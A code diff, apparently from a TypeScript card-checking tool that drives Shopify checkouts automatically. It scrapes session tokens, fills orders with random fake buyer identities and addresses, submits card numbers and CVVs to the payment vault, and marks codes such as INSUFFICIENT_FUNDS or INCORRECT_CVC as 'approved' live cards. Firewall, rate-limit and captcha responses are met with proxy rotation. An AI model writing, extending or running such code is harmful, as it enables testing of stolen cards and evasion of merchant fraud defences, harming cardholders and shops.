-    payment.paymentLines = paymentLines;
-    input.payment = payment;
-  }
-
-  if (hasCurrencyMismatch && sellerCurrency) {
-    const taxCurrency = asRecord(asRecord(taxes.proposedTotalAmount).value);
-    taxCurrency.currencyCode = sellerCurrency;
-    taxes.proposedTotalAmount = { value: taxCurrency };
-    const line = paymentLines[0] as Json | undefined;
-    if (line) {
-      const amount = asRecord(asRecord(line.amount).value);
-      amount.currencyCode = sellerCurrency;
-      line.amount = { value: amount };
-      payment.paymentLines = paymentLines;
-      input.payment = payment;
-    }
-    const buyerIdentity = asRecord(input.buyerIdentity);
-    const customer = asRecord(buyerIdentity.customer);
-    customer.presentmentCurrency = sellerCurrency;
-    buyerIdentity.customer = customer;
-    input.buyerIdentity = buyerIdentity;
-
-    const merchandise = asRecord(input.merchandise);
-    const lines = asArray(merchandise.merchandiseLines).map(asRecord);
-    const first = lines[0] as Json | undefined;
-    if (first) {
-      const expected = asRecord(asRecord(first.expectedTotalPrice).value);
-      expected.currencyCode = sellerCurrency;
-      first.expectedTotalPrice = { value: expected };
-      merchandise.merchandiseLines = lines;
-      input.merchandise = merchandise;
-    }
-
-    const delivery = asRecord(input.delivery);
-    const deliveryLines = asArray(delivery.deliveryLines).map(asRecord);
-    const firstDelivery = deliveryLines[0] as Json | undefined;
-    if (firstDelivery) {
-      const expected = asRecord(asRecord(firstDelivery.expectedTotalPrice).value);
-      if (Object.keys(expected).length > 0) {
-        expected.currencyCode = sellerCurrency;
-        firstDelivery.expectedTotalPrice = { value: expected };
-        delivery.deliveryLines = deliveryLines;
-        input.delivery = delivery;
       }
     }
-    proposal.currencycode = sellerCurrency;
-  }
-
-  if (hasDeliveryChanged) {
-    const sellerDelivery = asRecord(sellerProposal.delivery);
-    const sellerLines = asArray(sellerDelivery.deliveryLines);
-    if (sellerLines.length > 0) {
-      const delivery = asRecord(input.delivery);
-      delivery.deliveryLines = sellerLines;
-      input.delivery = delivery;
+    if (checkoutUrl.toLowerCase().includes("login")) {
+      return { success: false, message: "Site requires login!", gateway: gatewayFinal, price: priceFallback, currency };
     }
-  }
-
-  if (newQueueToken) {
-    variables.queueToken = newQueueToken;
-  }
-  variables.input = input;
-  return { ...payload, variables };
-}
-
-export type PollOutcome = {
-  readonly status: "confirmed" | "approved" | "declined" | "error" | "pending" | "retry";
-  readonly message: string;
-  readonly orderUrl: string;
-};
-
-const declinedReceiptCodes: ReadonlySet<string> = new Set([
-  "AMOUNT_TOO_SMALL",
-  "AUTHENTICATION_ERROR",
-  "AUTHENTICATION_REQUIRED",
-  "AUTHORIZATION_ERROR",
-  "CALL_ISSUER",
-  "CANCELED_PAYPAL_BILLING_AGREEMENT",
-  "CANCELLED_PAYMENT",
-  "CARD_DECLINED",
-  "EXPIRED_CARD",
-  "EXPIRED_BUYER_ACTION",
-  "FUNDING_ERROR",
-  "INCORRECT_NUMBER",
-  "INVALID_CURRENCY",
-  "INVALID_EXPIRY_DATE",
-  "INVALID_ITEM_TOTAL",
-  "INVALID_NUMBER",
-  "INVALID_PAYMENT_METHOD",
-  "INVALID_SHIPPING_ADDRESS",
-  "INVALID_TOKEN",
-  "INVOICE_ALREADY_PAID",
-  "MISSING_SHIPPING_ADDRESS",
-  "PICK_UP_CARD",
-  "PUBLIC_PAYMENT_ERROR",
-  "SHOP_PAY_DECLINED",
-  "TEST_MODE_LIVE_CARD",
-  "THIRD_PARTY_INTERNAL_ERROR",
-  "TOKEN_EXPIRED",
-  "TRANSIENT_ERROR",
-  "UNILATERAL_AUTH_ERROR",
-  "UNPROCESSABLE_TRANSACTION",
-  "PAYMENT_ABOVE_THRESHOLD",
-  "RISKY",
-]);
-
-const approvedReceiptCodes: ReadonlySet<string> = new Set([
-  "INCORRECT_ADDRESS",
-  "INCORRECT_CVC",
-  "INCORRECT_PIN",
-  "INCORRECT_ZIP",
-  "INSUFFICIENT_FUNDS",
-  "INVALID_CVC",
-  "NAME_MISMATCH",
-]);
-
-function receiptOrderUrl(receipt: Json): string {
-  const confirmation = asRecord(receipt.confirmationPage);
-  const url = asString(confirmation.url);
-  if (url) return url;
-  const postPurchase = asRecord(receipt.postPurchasePageUrl);
-  const postUrl = asString(postPurchase.url);
-  if (postUrl) return postUrl;
-  const redirect = asString(receipt.redirectUrl);
-  if (redirect) return redirect;
-  return "";
-}
-
-function interpretReceipt(receipt: Json, rawText: string): PollOutcome {
-  const typename = asString(receipt.__typename);
-  if (typename === "ProcessedReceipt") {
-    return { status: "confirmed", message: "Thank You", orderUrl: receiptOrderUrl(receipt) };
-  }
-  if (typename === "ActionRequiredReceipt") {
-    const action = asRecord(receipt.action);
-    if (asString(action.__typename) === "CompletePaymentChallenge") {
-      return { status: "approved", message: "OTP_REQUIRED", orderUrl: "" };
+    if (!sst) {
+      const lower = checkoutText.toLowerCase();
+      if (looksLikeBlockOrThrottle(checkoutText)) {
+        let why = "throttle/WAF";
+        if (lower.includes("too many") || lower.includes("rate")) why = "rate-limit";
+        else if (lower.includes("captcha")) why = "captcha";
+        return { success: false, message: `Change Proxy (no token: ${why})`, gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      return { success: false, message: `Failed to get session token (len=${checkoutText.length})`, gateway: gatewayFinal, price: priceFallback, currency };
     }
-    return { status: "approved", message: "ACTION_REQUIRED", orderUrl: "" };
-  }
-  if (typename === "FailedReceipt") {
-    const processingError = asRecord(receipt.processingError);
-    let code = asString(processingError.code) || "UNKNOWN_ERROR";
-    if (code === "GENERIC_ERROR") code = "CARD_DECLINED";
-    if (code === "PROCESSING_ERROR") {
-      return { status: "retry", message: "PROCESSING_ERROR", orderUrl: "" };
-    }
-    if (approvedReceiptCodes.has(code)) {
-      return { status: "approved", message: code, orderUrl: "" };
-    }
-    if (declinedReceiptCodes.has(code) || captchaReceiptCodes.has(code)) {
-      return { status: "declined", message: code, orderUrl: "" };
-    }
-    return { status: "retry", message: code, orderUrl: "" };
-  }
-  if (typename === "WaitingReceipt" || typename === "ProcessingReceipt") {
-    return { status: "pending", message: typename, orderUrl: "" };
-  }
-  if (rawText.toLowerCase().includes("thank_you") || rawText.includes("ProcessedReceipt")) {
-    return { status: "confirmed", message: "Thank You", orderUrl: "" };
-  }
-  return { status: "error", message: typename || "Unknown response", orderUrl: "" };
-}
 
-const captchaReceiptCodes: ReadonlySet<string> = new Set([
-  "CAPTCHA_REQUIRED",
-  "CHALLENGE_REQUIRED",
-  "CAPTCHA_METADATA_MISSING",
-]);
+    const unescaped = unescapeHtml(checkoutText);
+    const queueToken = extractQueueToken(checkoutText);
+    const stableId = extractStableId(checkoutText) || crypto.randomUUID();
+    const merch = extractMerchandiseId(checkoutText, variantIdFinal);
 
-export async function pollForReceipt(
-  session: Session,
-  cart: CartResult,
-  receiptId: string,
-): Promise<PollOutcome | null> {
-  const token = cleanCheckoutToken(cart.checkoutUrl, session.base, cart.stableId);
-  const url = `${session.base}/checkouts/unstable/graphql?operationName=PollForReceipt`;
-  const headers = checkoutHeaders(session, token, cart.sessionToken, "poll");
+    let htmlCurrency = "";
+    const presentment = /"presentmentCurrency"\s*:\s*"([A-Z]{3})"/.exec(unescaped);
+    if (presentment?.[1]) {
+      htmlCurrency = presentment[1];
+      if (htmlCurrency !== currency) currency = htmlCurrency;
+    } else {
+      const cc = /"currencyCode"\s*:\s*"([A-Z]{3})"/.exec(unescaped);
+      if (cc?.[1]) {
+        htmlCurrency = cc[1];
+        if (htmlCurrency !== currency) currency = htmlCurrency;
+      }
+    }
 
-  for (let attempt = 0; attempt < 8; attempt += 1) {
+    const buyerIdentity = extractBuyerIdentity(checkoutText);
+    const htmlCountry = buyerIdentity.countryCode;
+
+    let addr: CompactAddress;
+    let storeForced = false;
+    if (storeCountry) {
+      const candidateAddr = addressForCountry(storeCountry);
+      if (candidateAddr) {
+        if (!htmlCurrency) {
+          const targetCcy = currencyForCountry(storeCountry) || currency;
+          if (targetCcy && targetCcy !== currency) currency = targetCcy;
+        }
+        addr = candidateAddr;
+        storeForced = true;
+      } else {
+        addr = pickAddress(currency);
+      }
+    } else {
+      addr = pickAddress(currency);
+    }
+
+    let locale: string | null = null;
+    const localeMatch = /\/en-([a-z]{2})(?:\/|\?|$)/.exec(checkoutUrl);
+    if (localeMatch?.[1]) locale = localeMatch[1];
+    if (!storeForced && locale && localeCountry[locale]) {
+      const lc = localeCountry[locale] as string;
+      const lcAddr = addressForCountry(lc);
+      if (lcAddr) {
+        addr = lcAddr;
+        const targetCcy = countryCurrency[lc];
+        if (!htmlCurrency && targetCcy && targetCcy !== currency) currency = targetCcy;
+      }
+    }
+    if (!storeForced && htmlCountry && !(locale && localeCountry[locale])) {
+      if ((currency || "").toUpperCase() === "USD") {
+        addr = addressForCountry("US") as CompactAddress;
+      } else if (addressForCountry(htmlCountry)) {
+        addr = addressForCountry(htmlCountry) as CompactAddress;
+      }
+    }
+
+    const countryCode = addr.countryCode;
+    const [firstName, lastName] = randomName();
+    const buyer = buildBuyerAddress(addr, firstName, lastName);
+    const street = billingStreet(buyer, countryCode);
+
+    const buildId = extractBuildId(checkoutText);
+    const pciBuild = extractPciBuild(checkoutText);
+    const transformerFp = extractTransformerFingerprint(checkoutText);
+    const identSig = extractIdentificationSignature(checkoutText);
+    const scriptSig = extractScriptSignature(checkoutText);
+    void extractPaymentSessionScope(checkoutText);
+    const sessionIdentifier = extractSessionIdentifier(checkoutText);
+    const sourceToken = extractSourceToken(checkoutText);
+    const sourceType = extractSourceType(checkoutText);
+    void sourceToken;
+    void sourceType;
+
+    const gqlHeaders = buildGqlHeaders({
+      origin: checkoutOrigin,
+      sourceId,
+      sessionToken: sst,
+      referer: gqlReferer,
+      buildId: buildId || null,
+      identSig: identSig || null,
+      sessionIdentifier: sessionIdentifier || null,
+    });
+
+    let negotiatedStableId = stableId;
+    let deliveryStrategy = "";
+    let noDeliveryMode = !cartRequiresShipping;
+    let checkpointData: string | null = null;
+    let paymentIdentifier: string | null = null;
+    let paymentStableId: string | null = null;
+    let paymentDueAt: unknown = null;
+    let paymentSpecial: string | null = null;
+    let variabilityTerms: unknown = null;
+    let checkoutTotal: string | null = null;
+    let totalAmount: string | null = null;
+    let finalTotal = "0.00";
+
+    const initialDelivery: Json = {
+      deliveryLines: [initialShippingLine(street, negotiatedStableId)],
+      noDeliveryRequired: [],
+      useProgressiveRates: true,
+      supportsSplitShipping: true,
+    };
+    if (noDeliveryMode) {
+      initialDelivery.deliveryLines = [noneDeliveryLine(negotiatedStableId)];
+    }
+
+    const proposalVariables: Json = {
+      sessionInput: { sessionToken: sst },
+      queueToken: queueToken || "",
+      changesetTokens: [],
+      discounts: { lines: [], acceptUnexpectedDiscounts: true },
+      delivery: initialDelivery,
+      deliveryExpectations: { deliveryExpectationLines: [] },
+      merchandise: {
+        merchandiseLines: [
+          {
+            stableId,
+            merchandise: {
+              productVariantReference: {
+                id: `gid://shopify/ProductVariantMerchandise/${merch}`,
+                variantId: `gid://shopify/ProductVariant/${variantIdFinal}`,
+                properties: [],
+                sellingPlanId: null,
+                sellingPlanDigest: null,
+              },
+            },
+            quantity: { items: { value: 1 } },
+            expectedTotalPrice: { any: true },
+            lineComponentsSource: null,
+            lineComponents: [],
+          },
+        ],
+      },
+      payment: {
+        totalAmount: { any: true },
+        paymentLines: [],
+        billingAddress: { streetAddress: { ...street } },
+        creditCardBin: ccBin(card.number),
+        allowStoreCredit: false,
+      },
+      buyerIdentity: {
+        customer: { presentmentCurrency: currency, countryCode },
+        email: buyer.email,
+        emailChanged: false,
+        phoneCountryCode: countryCode,
+        phone: buyer.phone,
+        marketingConsent: [{ email: { consentState: "DECLINED", value: buyer.email } }],
+        messagingMarketingConsent: {
+          consentState: "DECLINED",
+          countryCode,
+          disclosureCountryCode: countryCode,
+        },
+        shopPayOptInPhone: { countryCode },
+        rememberMe: false,
+      },
+      tip: { tipLines: [] },
+      taxes: {
+        proposedAllocations: null,
+        proposedTotalAmount: { any: true },
+        proposedTotalIncludedAmount: null,
+        proposedMixedStateTotalAmount: null,
+        proposedExemptions: [],
+      },
+      note: { message: null, customAttributes: [] },
+      localizationExtension: { fields: [] },
+      nonNegotiableTerms: null,
+      scriptFingerprint: {
+        signature: scriptSig.signature || null,
+        signatureUuid: scriptSig.signatureUuid || null,
+        lineItemScriptChanges: [],
+        paymentScriptChanges: [],
+        shippingScriptChanges: [],
+      },
+      optionalDuties: { buyerRefusesDuties: false },
+    };
+    if (transformerFp) proposalVariables.transformerFingerprintV2 = transformerFp;
+
+    const proposalPayload: Record<string, unknown> = {
+      variables: proposalVariables,
+      operationName: "Proposal",
+    };
+
+    // ── P1 ──────────────────────────────────────────────────────
+    let p1 = await gqlCall(session, "Proposal", gqlHeaders, proposalPayload, checkoutText, checkoutOrigin, buildId || null);
+    if (p1.text === "Change Proxy") {
+      return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    if (isWafBlock(p1.text)) {
+      return { success: false, message: "Change Proxy (WAF on P1)", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    if (isCaptchaRequired(p1.text)) {
+      void extractRealErrorFromText(p1.text);
+      return { success: false, message: "CARD_DECLINED", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    let p1Json: Json;
     try {
-      const response = await session.request(url, {
-        method: "POST",
-        headers,
-        body: JSON.stringify({
-          query: POLL_QUERY,
-          variables: { receiptId, sessionToken: cart.sessionToken },
-          operationName: "PollForReceipt",
-        }),
-      });
-      if (response.status !== 200) {
-        await response.text();
-        continue;
-      }
-      const rawText = await response.text();
-      let payload: unknown;
-      try {
-        payload = JSON.parse(rawText) as unknown;
-      } catch {
-        continue;
-      }
-      const receipt = asRecord(asRecord(asRecord(asRecord(payload).data).receipt));
-      const outcome = interpretReceipt(receipt, rawText);
-      if (outcome.status === "pending") {
-        const pollDelay = Number(receipt.pollDelay ?? 500);
-        await Bun.sleep(Math.max(200, Math.min(pollDelay, 500)));
-        continue;
-      }
-      return outcome;
+      p1Json = asRecord(JSON.parse(p1.text));
     } catch {
-      continue;
+      if (looksLikeConnectionError(p1.text) || looksLikeBlockOrThrottle(p1.text)) {
+        return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      return { success: false, message: "Failed to parse proposal response", gateway: gatewayFinal, price: priceFallback, currency };
     }
-  }
+    if (Array.isArray(p1Json.errors) && p1Json.errors.length > 0) {
+      const first = asRecord(p1Json.errors[0]);
+      return { success: false, message: `GraphQL Error: ${asString(first.message) || "unknown"}`, gateway: gatewayFinal, price: priceFallback, currency };
+    }
 
-  return null;
+    let result = negotiateResult(p1Json);
+    let resultType = asString(result.__typename);
+    if (resultType === "CheckpointDenied") {
+      return { success: false, message: "Checkpoint Denied", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    if (resultType === "Throttled") {
+      let throttledOk = false;
+      for (let attempt = 0; attempt < 3; attempt += 1) {
+        const wait = Math.max(Number(result.pollAfter) || 2, 2) + attempt * 1.5;
+        await Bun.sleep(wait * 1000);
+        p1 = await gqlCall(session, "Proposal", gqlHeaders, proposalPayload, checkoutText, checkoutOrigin, buildId || null);
+        if (p1.text === "Change Proxy") {
+          return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        if (isWafBlock(p1.text)) {
+          return { success: false, message: "Change Proxy (WAF on P1-throttle)", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        let tj: Json;
+        try {
+          tj = asRecord(JSON.parse(p1.text));
+        } catch {
+          continue;
+        }
+        if (Array.isArray(tj.errors) && tj.errors.length > 0) {
+          return { success: false, message: `GraphQL Error: ${asString(asRecord(tj.errors[0]).message) || "unknown"}`, gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        p1Json = tj;
+        result = negotiateResult(tj);
+        resultType = asString(result.__typename);
+        if (resultType !== "Throttled") {
+          throttledOk = true;
+          break;
+        }
+      }
+      if (!throttledOk) {
+        return { success: false, message: "Throttled", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+    }
+
+    if (resultType === "NegotiationResultFailed") {
+      let realErr = extractRealErrorFromText(p1.text);
+      const upperErr = (realErr ?? "").toUpperCase();
+      if (upperErr.includes("INVALID_VARIABLE")) {
+        await Bun.sleep(800);
+        delete proposalVariables.checkpointData;
+        proposalVariables.queueToken = queueToken || "";
+        p1 = await gqlCall(session, "Proposal", gqlHeaders, proposalPayload, checkoutText, checkoutOrigin, buildId || null);
+        if (p1.text === "Change Proxy") {
+          return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        if (isWafBlock(p1.text)) {
+          return { success: false, message: "Change Proxy (WAF on P1-retry)", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        try {
+          p1Json = asRecord(JSON.parse(p1.text));
+        } catch {
+          if (looksLikeBlockOrThrottle(p1.text)) {
+            return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+          }
+          return { success: false, message: "Failed to parse proposal response", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        if (Array.isArray(p1Json.errors) && p1Json.errors.length > 0) {
+          return { success: false, message: `GraphQL Error: ${asString(asRecord(p1Json.errors[0]).message) || "unknown"}`, gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        result = negotiateResult(p1Json);
+        resultType = asString(result.__typename);
+        if (resultType === "NegotiationResultFailed") {
+          realErr = extractRealErrorFromText(p1.text);
+          return { success: false, message: realErr ?? "NEGOTIATION_FAILED", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+      } else {
+        return { success: false, message: realErr ?? "NEGOTIATION_FAILED", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+    }
+
+    checkpointData = asString(result.checkpointData) || null;
+    const queueTokenNext = asString(result.queueToken);
+    if (queueTokenNext) {
+      proposalVariables.queueToken = queueTokenNext;
+      gqlHeaders["x-checkout-queue-token"] = queueTokenNext;
+    }
+    if (checkpointData) proposalVariables.checkpointData = checkpointData;
+
+    let seller = asRecord(result.sellerProposal);
+    if (hasActiveCaptcha(seller)) {
+      return { success: false, message: "CARD_DECLINED", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+
+    const buyerProposal = asRecord(result.buyerProposal);
+    const buyerLines = asArray(asRecord(buyerProposal.merchandise).merchandiseLines);
+    if (buyerLines.length > 0) {
+      const bsid = asString(asRecord(buyerLines[0]).stableId);
+      if (bsid) negotiatedStableId = bsid;
+    }
+    const sellerLines = asArray(asRecord(seller.merchandise).merchandiseLines);
+    if (sellerLines.length > 0) {
+      const msid = asString(asRecord(sellerLines[0]).stableId);
+      if (msid) negotiatedStableId = msid;
+    }
+    const deliveryData = asRecord(seller.delivery);
+    let deliveryTypeName = asString(deliveryData.__typename);
+    const firstDeliveryLine = asArray(deliveryData.deliveryLines).map(asRecord)[0] ?? {};
+    const merchStable = extractMerchStableId(firstDeliveryLine);
+    if (merchStable) negotiatedStableId = merchStable;
+    const requiresShippingLine = extractRequiresShippingFromLine(firstDeliveryLine);
+    const strategyHandle = resolveDeliveryStrategy(firstDeliveryLine);
+    if (strategyHandle) deliveryStrategy = strategyHandle;
+
+    if (deliveryTypeName === "FilledDeliveryTerms" && seller.isShippingRequired === false) {
+      noDeliveryMode = true;
+    } else if (deliveryTypeName === "FilledDeliveryTerms" && requiresShippingLine === false) {
+      noDeliveryMode = true;
+    }
+
+    if (deliveryTypeName === "PendingTerms") {
+      await Bun.sleep(1500);
+      p1 = await gqlCall(session, "Proposal", gqlHeaders, proposalPayload, checkoutText, checkoutOrigin, buildId || null);
+      if (p1.text === "Change Proxy") {
+        return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      if (isWafBlock(p1.text)) {
+        return { success: false, message: "Change Proxy (WAF on P1-retry)", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      if (isCaptchaRequired(p1.text)) {
+        return { success: false, message: "CARD_DECLINED", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      try {
+        const pj = asRecord(JSON.parse(p1.text));
+        const r = negotiateResult(pj);
+        const pjQueue = asString(r.queueToken);
+        if (pjQueue) {
+          proposalVariables.queueToken = pjQueue;
+          gqlHeaders["x-checkout-queue-token"] = pjQueue;
+        }
+        const pjCheckpoint = asString(r.checkpointData);
+        if (pjCheckpoint) {
+          checkpointData = pjCheckpoint;
+          proposalVariables.checkpointData = pjCheckpoint;
+        }
+        seller = asRecord(r.sellerProposal);
+        const pd = asRecord(seller.delivery);
+        deliveryTypeName = asString(pd.__typename);
+        const dl = asArray(pd.deliveryLines).map(asRecord)[0] ?? {};
+        const h = resolveDeliveryStrategy(dl);
+        if (h) deliveryStrategy = h;
+        const sid = extractMerchStableId(dl);
+        if (sid) negotiatedStableId = sid;
+      } catch {
+        // ignore
+      }
+    }
+
+    if (deliveryTypeName === "UnavailableTerms" && !noDeliveryMode) {
+      try {
+        const nonePayloadVariables: Json = {
+          ...proposalVariables,
+          delivery: {
+            deliveryLines: [noneDeliveryLine(negotiatedStableId)],
+            noDeliveryRequired: [],
+            useProgressiveRates: true,
+            interfaceFlow: "SHOPIFY",
+            supportsSplitShipping: true,
+          },
+        };
+        const noneOutcome = await gqlCall(
+          session,
+          "Proposal",
+          gqlHeaders,
+          { variables: nonePayloadVariables, operationName: "Proposal" },
+          checkoutText,
+          checkoutOrigin,
+          buildId || null,
+        );
+        if (noneOutcome.text && noneOutcome.text !== "Change Proxy") {
+          const nj = asRecord(JSON.parse(noneOutcome.text));
+          const nr = negotiateResult(nj);
+          const ns = asRecord(nr.sellerProposal);
+          const nd = asRecord(ns.delivery);
+          const ndt = asString(nd.__typename);
+          const nct =
+            positiveAmount(asRecord(asRecord(ns.checkoutTotal).value).amount) ??
+            positiveAmount(asRecord(asRecord(ns.total).value).amount);
+          if (ndt === "FilledDeliveryTerms" || nct) {
+            noDeliveryMode = true;
+            const nQueue = asString(nr.queueToken);
+            if (nQueue) {
+              proposalVariables.queueToken = nQueue;
+              gqlHeaders["x-checkout-queue-token"] = nQueue;
+            }
+            const nCheckpoint = asString(nr.checkpointData);
+            if (nCheckpoint) {
+              checkpointData = nCheckpoint;
+              proposalVariables.checkpointData = nCheckpoint;
+            }
+            const amtN = extractAmountsFromSeller(ns);
+            if (amtN.checkoutTotal) checkoutTotal = amtN.checkoutTotal;
+            if (amtN.total) totalAmount = amtN.total;
+            if (amtN.paymentIdentifier) paymentIdentifier = amtN.paymentIdentifier;
+            if (amtN.gateway) gatewayFinal = amtN.gateway;
+            if (amtN.paymentStableId) paymentStableId = amtN.paymentStableId;
+            if (amtN.paymentDueAt !== null && amtN.paymentDueAt !== undefined) paymentDueAt = amtN.paymentDueAt;
+            if (amtN.paymentSpecial) paymentSpecial = amtN.paymentSpecial;
+            if (amtN.flexibilityTerms) variabilityTerms = amtN.flexibilityTerms;
+            seller = ns;
+          }
+        }
+      } catch {
+        // ignore
+      }
+    }
+
+    let activeDeliveryInput: Json;
+    if (noDeliveryMode) {
+      activeDeliveryInput = {
+        deliveryLines: [noneDeliveryLine(negotiatedStableId)],
+        noDeliveryRequired: [],
+        useProgressiveRates: true,
+        interfaceFlow: "SHOPIFY",
+        supportsSplitShipping: true,
+      };
+    } else {
+      activeDeliveryInput = {
+        deliveryLines: [shippingDeliveryLine(negotiatedStableId, deliveryStrategy, street)],
+        noDeliveryRequired: [],
+        useProgressiveRates: true,
+        interfaceFlow: "SHOPIFY",
+        supportsSplitShipping: true,
+      };
+    }
+    proposalVariables.delivery = activeDeliveryInput;
+    asRecord(proposalVariables.payment).billingAddress = { streetAddress: { ...street } };
+    void seller;
+    void pageId;
+    void attemptToken;
+    void variabilityTerms;
+
+    // ── P2 ──────────────────────────────────────────────────────
+    p1 = await gqlCall(session, "Proposal", gqlHeaders, proposalPayload, checkoutText, checkoutOrigin, buildId || null);
+    if (p1.text === "Change Proxy") {
+      return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    if (isWafBlock(p1.text)) {
+      return { success: false, message: "Change Proxy (WAF on P2)", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    if (isCaptchaRequired(p1.text)) {
+      return { success: false, message: "CARD_DECLINED", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    let p2Json: Json;
+    try {
+      p2Json = asRecord(JSON.parse(p1.text));
+    } catch {
+      if (looksLikeConnectionError(p1.text)) {
+        return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      return { success: false, message: "Delivery parse error", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    if (Array.isArray(p2Json.errors) && p2Json.errors.length > 0) {
+      return { success: false, message: `Delivery error: ${asString(asRecord(p2Json.errors[0]).message)}`, gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    const r2 = negotiateResult(p2Json);
+    const s2 = asRecord(r2.sellerProposal);
+    if (hasActiveCaptcha(s2)) {
+      return { success: false, message: "CARD_DECLINED", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    const q2 = asString(r2.queueToken);
+    if (q2) {
+      proposalVariables.queueToken = q2;
+      gqlHeaders["x-checkout-queue-token"] = q2;
+    }
+    const c2 = asString(r2.checkpointData);
+    if (c2) {
+      checkpointData = c2;
+      proposalVariables.checkpointData = c2;
+    }
+
+    let amt = extractAmountsFromSeller(s2);
+    checkoutTotal = amt.checkoutTotal;
+    totalAmount = amt.total;
+    paymentIdentifier = amt.paymentIdentifier || null;
+    if (amt.gateway) gatewayFinal = amt.gateway;
+    paymentStableId = amt.paymentStableId;
+    paymentDueAt = amt.paymentDueAt;
+    paymentSpecial = amt.paymentSpecial;
+    if (amt.flexibilityTerms) variabilityTerms = amt.flexibilityTerms;
+    let deliveryUnavailable = asString(asRecord(s2.delivery).__typename) === "UnavailableTerms";
+
+    const needsTotalPoll =
+      positiveAmount(checkoutTotal) === null && positiveAmount(totalAmount) === null;
+    if (needsTotalPoll) {
+      for (let pollIdx = 0; pollIdx < P2_TOTAL_POLL_MAX; pollIdx += 1) {
+        await Bun.sleep(Math.min(1000 + 200 * pollIdx, 2500));
+        p1 = await gqlCall(session, "Proposal", gqlHeaders, proposalPayload, checkoutText, checkoutOrigin, buildId || null);
+        if (p1.text === "Change Proxy") {
+          return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        if (isWafBlock(p1.text)) {
+          return { success: false, message: "Change Proxy (WAF on total-poll)", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        if (isCaptchaRequired(p1.text)) {
+          return { success: false, message: "CARD_DECLINED", gateway: gatewayFinal, price: priceFallback, currency };
+        }
+        try {
+          const pj = asRecord(JSON.parse(p1.text));
+          const rTp = negotiateResult(pj);
+          const sTp = asRecord(rTp.sellerProposal);
+          const qTp = asString(rTp.queueToken);
+          if (qTp) {
+            proposalVariables.queueToken = qTp;
+            gqlHeaders["x-checkout-queue-token"] = qTp;
+          }
+          const cTp = asString(rTp.checkpointData);
+          if (cTp) {
+            checkpointData = cTp;
+            proposalVariables.checkpointData = cTp;
+          }
+          amt = extractAmountsFromSeller(sTp);
+          if (amt.checkoutTotal) checkoutTotal = amt.checkoutTotal;
+          if (amt.total) totalAmount = amt.total;
+          if (amt.paymentIdentifier) paymentIdentifier = amt.paymentIdentifier;
+          if (amt.gateway) gatewayFinal = amt.gateway;
+          if (amt.paymentStableId) paymentStableId = amt.paymentStableId;
+          if (amt.paymentDueAt !== null && amt.paymentDueAt !== undefined) paymentDueAt = amt.paymentDueAt;
+          if (amt.paymentSpecial) paymentSpecial = amt.paymentSpecial;
+          if (amt.flexibilityTerms) variabilityTerms = amt.flexibilityTerms;
+          deliveryUnavailable = asString(asRecord(sTp.delivery).__typename) === "UnavailableTerms";
+          if (positiveAmount(checkoutTotal) || positiveAmount(totalAmount)) break;
+        } catch {
+          continue;
+        }
+      }
+    }
+
+    const resolvedTotal = positiveAmount(checkoutTotal) ?? positiveAmount(totalAmount);
+    if (resolvedTotal === null) {
+      if (deliveryUnavailable) {
+        return { success: false, message: "DELIVERY_UNAVAILABLE", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      return { success: false, message: "TOTAL_NOT_RESOLVED", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    finalTotal = Number(resolvedTotal).toFixed(2);
+    const reportTotal = finalTotal;
+
+    if (!paymentIdentifier) {
+      return { success: false, message: "No valid payment method", gateway: gatewayFinal, price: reportTotal, currency };
+    }
+
+    // ── Vault ────────────────────────────────────────────────────
+    const ccSpaced = ccDigits(card.number).replace(/(\d{4})(?=\d)/g, "$1 ");
+    const vaultPayload = {
+      credit_card: {
+        number: ccSpaced,
+        month: card.month,
+        year: card.year,
+        verification_value: card.cvv,
+        start_month: null,
+        start_year: null,
+        issue_number: "",
+        name: `${firstName} ${lastName}`,
+      },
+      payment_session_scope: ourl.replace("https://", "").replace("http://", "").replace("www.", ""),
+    };
+    const vaultReferer = `https://checkout.pci.shopifyinc.com/build/${pciBuild}/number-ltr.html?identifier=&locationURL=`;
+    const vaultHeaders: Record<string, string> = {
+      accept: "application/json",
+      "content-type": "application/json",
+      origin: "https://checkout.pci.shopifyinc.com",
+      referer: vaultReferer,
+      "sec-fetch-dest": "empty",
+      "sec-fetch-mode": "cors",
+      "sec-fetch-site": "same-origin",
+    };
+    if (identSig) vaultHeaders["shopify-identification-signature"] = identSig;
+
+    let vaultToken: string | null = null;
+    let vaultLastError: string | null = null;
+    for (let attempt = 0; attempt < 2; attempt += 1) {
+      try {
+        const response = await session.request("https://checkout.pci.shopifyinc.com/sessions", {
+          method: "POST",
+          headers: vaultHeaders,
+          body: JSON.stringify(vaultPayload),
+        });
+        if (response.status === 429) {
+          await Bun.sleep(3000);
+          continue;
